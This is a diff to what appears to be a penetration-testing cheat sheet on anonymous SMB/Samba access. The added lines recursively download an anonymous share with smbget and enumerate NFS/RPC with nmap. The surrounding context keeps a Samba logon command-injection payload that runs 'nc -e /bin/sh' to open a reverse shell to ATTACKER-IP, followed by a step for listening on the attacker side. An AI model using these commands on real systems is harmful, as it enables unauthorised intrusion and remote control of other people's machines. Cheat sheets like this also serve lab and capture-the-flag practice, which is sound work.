@@ -36,9 +36,19 @@ Connect to client without user name or password:
 
 `smbclient //ip/tmp`
 
+**You can recursively download the SMB share too. Submit the username and password as nothing.**
+
+`smbget -R smb://<ip>/anonymous`
+
 **Spin shell after logging in anonymous**
 
 **logon "./=`nohup nc -e /bin/sh ATTACKER-IP ATTACKER-PORT"**
+
+**ENUMERATE RPC**
+
+`nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.129.16`
+
+
 
 **from attacker listen on port coming form samba:**
 
